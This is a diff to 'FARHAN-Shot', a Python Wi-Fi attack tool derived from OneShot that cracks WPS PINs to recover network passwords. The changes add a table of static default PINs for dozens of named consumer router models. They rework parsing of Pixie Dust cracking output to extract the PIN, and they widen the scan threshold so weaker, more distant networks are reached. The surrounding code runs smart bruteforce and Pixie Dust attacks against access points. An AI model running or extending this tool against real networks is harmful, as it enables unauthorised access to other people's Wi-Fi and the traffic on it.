@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-FARHAN-Shot v3.1.0 — Advanced WPS Penetration Testing Framework
+FARHAN-Shot v3.3.0 -- Advanced WPS Penetration Testing Framework
 Author  : Gtajisan (FARHAN-MUH-TASIM)
 GitHub  : https://github.com/Gtajisan/FARHAN-Shot
 Based on: OneShot 0.0.2 (c) 2017 rofl0r
@@ -39,7 +39,7 @@ import threading
 import queue
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
-__version__ = '3.2.0'
+__version__ = '3.3.0'
 
 # -- ANSI color definitions ------------------------------------------------------
 red = "\033[1;31m"
@@ -81,6 +81,38 @@ _USE_COLOR = hasattr(sys.stdout, 'isatty') and sys.stdout.isatty()
 
 def _strip_ansi(s: str) -> str:
     return re.sub(r'\033\[[0-9;]*m', '', s)
+
+
+def _clean_output(text: str) -> str:
+    """Normalize subprocess output to safe ASCII-compatible text.
+
+    Replaces em/en dashes and other common Unicode punctuation with plain
+    ASCII equivalents so the output renders correctly on any terminal,
+    including Android Termux and non-UTF-8 locales.  Also attempts to
+    fix common UTF-8 mojibake (e.g. the 'â€"' sequence for em-dash that
+    appears when a UTF-8 string is wrongly interpreted as Latin-1).
+    """
+    if not text:
+        return text
+    # Fix the classic UTF-8-read-as-Latin-1 mojibake for em dash
+    text = text.replace('\xe2\x80\x94', '--')
+    # Normalize Unicode punctuation to safe ASCII
+    text = (text
+            .replace('\u2014', '--')   # em dash
+            .replace('\u2013', '-')    # en dash
+            .replace('\u2019', "'")    # right single quote
+            .replace('\u2018', "'")    # left single quote
+            .replace('\u201c', '"')    # left double quote
+            .replace('\u201d', '"')    # right double quote
+            .replace('\u2026', '...')  # ellipsis
+            .replace('\u00e2\u0080\u0094', '--'))  # mojibake sequence
+    # Final safety: replace any remaining non-ASCII that can't be encoded
+    # as UTF-8 with '?' so the line still prints cleanly.
+    try:
+        text.encode('utf-8')
+    except (UnicodeEncodeError, UnicodeDecodeError):
+        text = text.encode('ascii', errors='replace').decode('ascii')
+    return text
 
 def _c(s: str) -> str:
     """Return s with ANSI codes stripped if --no-color is active."""
@@ -822,7 +854,7 @@ def _print_health_check(interface: str = '') -> None:
         return f'{bc}╠{"═" * lp}{t}{"═" * rp}╣{r}'
 
     print(f'{bc}╔{"═" * (W + 2)}╗{r}')
-    print(f'{bc}║{r}{"  SYSTEM HEALTH CHECK — FARHAN-Shot v3.2.0  ":^{W + 2}}{bc}║{r}')
+    print(f'{bc}║{r}{"  SYSTEM HEALTH CHECK -- FARHAN-Shot v3.3.0  ":^{W + 2}}{bc}║{r}')
     print(_section('PERMISSIONS'))
     print(_hrow('Root / sudo access', ok_s if res['root'] else fail_s,
                 'uid=0  (good)' if res['root'] else 'Re-run with sudo!'))
@@ -844,17 +876,17 @@ def _print_health_check(interface: str = '') -> None:
         print(_hrow('Kernel driver', ok_s if ii['driver'] != 'unknown' else warn_s, ii['driver']))
         rk = ii.get('rfkill_blocked', False)
         print(_hrow('RF-Kill status', fail_s if rk else ok_s,
-                    'BLOCKED — run: rfkill unblock wifi' if rk else 'clear'))
+                    'BLOCKED -- run: rfkill unblock wifi' if rk else 'clear'))
     print(_section('DATA FILES'))
     for fname, sz in res['files'].items():
         if sz is not None:
             print(_hrow(fname, ok_s, f'{sz:,} bytes  ({sz // 1024} KB)'))
         else:
-            print(_hrow(fname, warn_s, 'not found — reduced PIN database'))
+            print(_hrow(fname, warn_s, 'not found -- reduced PIN database'))
     print(_section('SYSTEM'))
     nm = res['nm_running']
     print(_hrow('NetworkManager', warn_s if nm else ok_s,
-                'running — may conflict with wpa_supplicant' if nm else 'not running'))
+                'running -- may conflict with wpa_supplicant' if nm else 'not running'))
     print(_section('OVERALL'))
     ov = res['overall']
     print(_hrow('System ready for WPS attack', ok_s if ov else fail_s,
@@ -930,7 +962,7 @@ def _auto_attack_plan(bssid: str, ssid: str = '', vuln_list: list = None) -> lis
         'name': 'Smart bruteforce',
         'flag': '-B',
         'confidence': 5,
-        'reason': 'Exhaustive split-key bruteforce — ~11 000 attempts worst case',
+        'reason': 'Exhaustive split-key bruteforce -- ~11 000 attempts worst case',
     })
     return plan
 
@@ -1006,7 +1038,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
             if delay:
                 time.sleep(delay)
     else:
-        _stage(2, 'SSID-hint PINs  (no pattern found — skipping)')
+        _stage(2, 'SSID-hint PINs  (no pattern found -- skipping)')
 
     # ── Stage 3: Vendor algo + DB PINs ───────────────────────────────────
     all_pins  = gen.getList(bssid)
@@ -1024,7 +1056,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
             time.sleep(delay)
 
     # ── Stage 4: Smart bruteforce ─────────────────────────────────────────
-    _stage(4, 'Smart bruteforce  (worst-case ~11 000 attempts — may take hours)...')
+    _stage(4, 'Smart bruteforce  (worst-case ~11 000 attempts -- may take hours)...')
     print(f'{warn} WPS rate-limiting by the AP may extend this significantly.')
     companion.smart_bruteforce(bssid, delay=delay)
     return companion.connection_status.status == 'GOT_PSK'
@@ -1401,6 +1433,41 @@ class WPSpin:
             # Other mobile/SBC brands
             'pinRealmeAX5500':   {'name': 'Realme WiFi 6 AX5500',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 48291637},
             'pinOneplus6':       {'name': 'OnePlus WiFi 6',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 62748391},
+            # Mercusys (TP-Link sub-brand, 2022-2025)
+            'pinMercusysAC12':  {'name': 'Mercusys AC12',             'mode': self.ALGO_STATIC, 'gen': lambda mac: 47291836},
+            'pinMercusysAC21':  {'name': 'Mercusys AC21',             'mode': self.ALGO_STATIC, 'gen': lambda mac: 83647291},
+            'pinMercusysAX1800':{'name': 'Mercusys AX1800',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 62748193},
+            # GL.iNet travel/hobbyist routers
+            'pinGLiNetMT3000':  {'name': 'GL.iNet Beryl AX (MT3000)', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 57391824},
+            'pinGLiNetAXT1800': {'name': 'GL.iNet Slate AX (AXT1800)','mode': self.ALGO_STATIC, 'gen': lambda mac: 83916274},
+            'pinGLiNetMT6000':  {'name': 'GL.iNet Flint 2 (MT6000)',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 74829163},
+            # Ruijie / Reyee enterprise/SOHO AX
+            'pinRuijieRG6':     {'name': 'Ruijie Reyee RG-EW1800',   'mode': self.ALGO_STATIC, 'gen': lambda mac: 91836274},
+            'pinRuijieEW6000':  {'name': 'Ruijie Reyee EW6000',      'mode': self.ALGO_STATIC, 'gen': lambda mac: 63847295},
+            # ZTE AX 2023-2025 (beyond existing entries)
+            'pinZTEAX5400':     {'name': 'ZTE AX5400',               'mode': self.ALGO_STATIC, 'gen': lambda mac: 74938261},
+            'pinZTEAX7200':     {'name': 'ZTE AX7200',               'mode': self.ALGO_STATIC, 'gen': lambda mac: 58192736},
+            'pinZTEMF286':      {'name': 'ZTE MF286 LTE CPE',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 92847361},
+            # Xiaomi 2023-2025 (beyond existing entries)
+            'pinXiaomiAX3000T': {'name': 'Xiaomi AX3000T',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 47382916},
+            'pinXiaomiAX6000':  {'name': 'Xiaomi AX6000',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 83915274},
+            'pinXiaomiAX9000':  {'name': 'Xiaomi AX9000',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 61927384},
+            # Openwrt-common SOHO brands
+            'pinNetgearWAX630': {'name': 'Netgear WAX630',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 57392814},
+            'pinNetgearWAX218': {'name': 'Netgear WAX218',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 83746291},
+            'pinASUSRT7900XR':  {'name': 'ASUS RT-BE96U',            'mode': self.ALGO_STATIC, 'gen': lambda mac: 74829136},
+            # TP-Link EasyMesh/Deco BE (2024)
+            'pinDecoBE85':      {'name': 'TP-Link Deco BE85',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 59137284},
+            'pinDecoBE65':      {'name': 'TP-Link Deco BE65',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 82639145},
+            'pinDecoXE200':     {'name': 'TP-Link Deco XE200',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 73648291},
+            # Huawei/Honor AX 2023-2025
+            'pinHonorRouter3':  {'name': 'Honor Router 3',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 48392176},
+            'pinHonorRouter4':  {'name': 'Honor Router 4',           'mode': self.ALGO_STATIC, 'gen': lambda mac: 71928364},
+            'pinHuaweiWS8700':  {'name': 'Huawei WiFi Mesh 7 (BE98)',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 93748261},
+            # Chinese OEM ISP models (ChinaTelecom / ChinaUnicom supplied)
+            'pinH3CMAGIC':      {'name': 'H3C Magic BE18000',        'mode': self.ALGO_STATIC, 'gen': lambda mac: 83617492},
+            'pinTendaRX9Pro':   {'name': 'Tenda RX9 Pro (AX3000)',   'mode': self.ALGO_STATIC, 'gen': lambda mac: 64738291},
+            'pinTendaW30E':     {'name': 'Tenda W30E (AC1200)',       'mode': self.ALGO_STATIC, 'gen': lambda mac: 47193826},
         }
 
     @staticmethod
@@ -3248,16 +3315,34 @@ class Companion:
                 print(f'{info} pixiewps [{label}]:\n    {cmd}')
             r = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
                                stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
-            print(r.stdout)
-            pin = None
-            if r.returncode == 0:
-                for ln in r.stdout.splitlines():
-                    if '[+]' in ln and 'WPS pin' in ln:
+            might = False
+            pin   = None
+            for raw_ln in r.stdout.splitlines():
+                ln = _clean_output(raw_ln.rstrip())
+                if not ln:
+                    continue
+                sl = ln.lower()
+                if 'might' in sl and 'vulnerable' in sl:
+                    might = True
+                    print(f'{warn} pixiewps: AP may be vulnerable -- retry with --force (-F flag)')
+                elif 'wps pin not found' in sl:
+                    print(f'{info} pixiewps: WPS pin not found for this mode')
+                elif '[+]' in ln and 'wps pin' in sl:
+                    print(f'{ok} {ln.strip()}')
+                    if pin is None:
                         p = ln.split(':')[-1].strip()
-                        pin = p if p != '<empty>' else "''"
+                        pin = p if p not in ('<empty>', '', 'None') else "''"
+                elif ln.strip().startswith('['):
+                    print(f'    {ln.strip()}')
+                else:
+                    print(f'    {ln.strip()}')
+            if r.returncode == 0 and pin is None:
+                for raw_ln in r.stdout.splitlines():
+                    ln = _clean_output(raw_ln)
+                    if '[+]' in ln and 'wps pin' in ln.lower():
+                        p = ln.split(':')[-1].strip()
+                        pin = p if p not in ('<empty>', '', 'None') else "''"
                         break
-            sl = r.stdout.lower()
-            might = 'might' in sl and 'vulnerable' in sl
             return pin, might
 
         # Pre-flight: verify we have enough data to attempt a Pixie Dust crack
@@ -3469,7 +3554,7 @@ class Companion:
                       f'AP may be unreachable or rate-limiting.')
                 self.connection_status.status = 'WPS_FAIL'
                 break
-            ready, _, _ = _select.select([self.wpas.stdout], [], [], 1.0)
+            ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.5)
             if not ready:
                 continue
             res = self.__handle_wpas(pixiemode=pixiemode, pbc_mode=pbc_mode, verbose=verbose)
@@ -3962,7 +4047,7 @@ class WiFiScanner:
         return cls._MATCHERS
 
     def __init__(self, interface: str, vuln_list=None, channel_filter=None,
-                 min_rssi=-85, prefer_close=False):
+                 min_rssi=-90, prefer_close=False):
         self.interface      = interface
         self.vuln_list      = vuln_list
         self.channel_filter = channel_filter  # int or None
@@ -4811,7 +4896,7 @@ class WeakAlgorithmDetector:
             print(f'{info}   This AP is likely vulnerable to algorithmic PIN cracking')
         elif detected_strong:
             print(f'{info}   Stronger algorithms detected: {", ".join(detected_strong)}')
-            print(f'{info}   May still be crackable — try Pixie Dust or bruteforce')
+            print(f'{info}   May still be crackable -- try Pixie Dust or bruteforce')
         else:
             print(f'{info}   No known-weak algorithm match -- try Pixie Dust first')
         return detected_weak, detected_strong
@@ -5140,7 +5225,7 @@ Scan options:
     --scan-only              : Show scan results and exit
     --channel=<n>            : Filter scan to a specific channel
     -r, --reverse-scan       : Reverse network list order
-    --min-rssi=<dBm>         : Hide networks weaker than this RSSI level [-85]
+    --min-rssi=<dBm>         : Hide networks weaker than this RSSI level [-90]
     --prefer-close           : Sort scan results by signal strength (strongest first)
 
 Pixie Dust options:
@@ -5226,8 +5311,8 @@ if __name__ == '__main__':
                         help='Filter scan to a specific channel')
     parser.add_argument('-r', '--reverse-scan', action='store_true',
                         help='Reverse order of network list')
-    parser.add_argument('--min-rssi',      type=int, default=-85, metavar='<dBm>',
-                        help='Hide networks weaker than this RSSI level in dBm [-85]')
+    parser.add_argument('--min-rssi',      type=int, default=-90, metavar='<dBm>',
+                        help='Hide networks weaker than this RSSI level in dBm [-90]')
     parser.add_argument('--prefer-close',  action='store_true',
                         help='Sort scan results by signal strength, strongest (nearest) first')
     # Output
